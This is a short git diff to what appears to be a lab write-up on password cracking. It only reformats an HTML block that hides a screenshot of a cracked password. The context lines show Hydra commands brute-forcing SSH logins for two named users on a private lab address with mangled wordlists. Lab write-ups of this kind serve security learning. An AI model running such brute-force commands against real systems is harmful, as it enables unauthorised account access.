@@ -109,8 +109,7 @@ I'm going to use Hydra.
 
 3. Cracking Frodo<br>
 `hydra -l frodo.baggins -P frodo-mangled.txt -t 3 10.0.5.21 ssh`
-    > <details><summary>Password</summary>
-<img width="857" height="514" alt="image" src="https://github.com/user-attachments/assets/77ca9d99-a521-4b04-a01a-d79d48266ed0" /></details>
+    > <details><summary>Password</summary><img width="857" height="514" alt="image" src="https://github.com/user-attachments/assets/77ca9d99-a521-4b04-a01a-d79d48266ed0" /></details>
 
 4. Cracking Samwise<br>
 `hydra -l samwise.gamgee -P samwise-mangled.txt -t 3 10.0.5.21 ssh`
